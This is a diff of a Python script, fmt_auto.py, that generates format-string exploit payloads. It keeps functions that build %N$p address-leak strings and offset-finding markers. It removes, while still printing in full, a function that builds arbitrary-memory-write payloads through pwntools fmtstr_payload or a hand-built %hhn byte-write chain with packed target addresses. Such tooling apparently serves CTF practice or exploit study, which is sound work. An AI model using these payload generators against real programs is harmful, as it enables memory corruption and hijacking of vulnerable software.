@@ -11,7 +11,7 @@ Example:
     python3 fmt_auto.py write 0x404020 0x401234
 """
 import sys
-from struct import pack
+
 
 def gen_leak_payload(offset, count=1):
     """生成泄露地址的 payload."""
@@ -20,39 +20,6 @@ def gen_leak_payload(offset, count=1):
         payloads.append(f"%{offset + i}$p")
     return ".".join(payloads)
 
-def gen_write_payload(addr, value, offset, write_size='byte'):
-    """生成 format string 写入 payload (pwntools fmtstr_payload 更可靠, 此处提供原理版)."""
-    try:
-        from pwn import fmtstr_payload
-        return fmtstr_payload(offset, {addr: value}, write_size=write_size)
-    except ImportError:
-        # 手动生成 (仅支持写入 1-2 字节场景, 复杂场景请用 pwntools)
-        writes = []
-        for i in range(8):
-            byte_val = (value >> (i * 8)) & 0xff
-            target = addr + i
-            writes.append((byte_val, target))
-
-        # 按写入值排序以最小化 padding
-        writes.sort(key=lambda x: x[0])
-
-        payload = b""
-        addrs = b""
-        printed = 0
-        for idx, (val, target) in enumerate(writes):
-            if val == 0:
-                val = 256
-            to_print = val - printed
-            if to_print > 0:
-                payload += f"%{to_print}c".encode()
-            payload += f"%{offset + idx}$hhn".encode()
-            addrs += pack("<Q", target)
-            printed = val % 256
-
-        # Pad payload to align addresses
-        while (len(payload) % 8) != 0:
-            payload += b"X"
-        return payload + addrs
 
 def find_offset_payload(marker="AAAAAAAA"):
     """生成用于寻找偏移的 payload."""
